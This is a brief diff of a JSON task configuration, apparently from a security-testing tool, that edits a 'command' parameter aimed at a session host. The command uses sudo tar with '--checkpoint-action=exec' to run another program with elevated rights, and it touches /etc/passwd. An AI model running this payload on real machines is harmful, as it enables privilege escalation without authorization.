@@ -34,7 +34,7 @@
       "target": "{session.host}",
       "params": {
         "path": "{session.path}",
-        "command": "sudo tar -cf /dev/null /etc/passwd --checkpoint=1 --checkpoint-action=exec=id",
+        "command": "cmd=sudo tar -cf /dev/null /etc/passwd --checkpoint=1 --checkpoint-action=exec=id",
         "timeout": 10
       }
     }
